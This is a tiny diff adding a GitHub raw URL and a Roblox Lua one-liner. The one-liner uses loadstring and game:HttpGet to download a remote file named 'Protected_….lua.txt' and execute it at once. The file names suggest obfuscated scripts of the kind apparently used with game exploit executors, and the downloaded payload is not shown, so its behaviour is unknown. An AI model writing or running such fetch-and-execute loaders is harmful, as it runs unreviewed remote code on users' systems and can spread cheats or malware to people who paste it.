@@ -1,0 +1,3 @@
+https://raw.githubusercontent.com/Mando300and1/urban-octo-doodle/refs/heads/main/Protected_6406327873945840.lua.txt
+
+loadstring(game:HttpGet("https://raw.githubusercontent.com/Mando300and1/ubiquitous-tribble/refs/heads/main/Protected_6598200119292339.lua.txt"))()
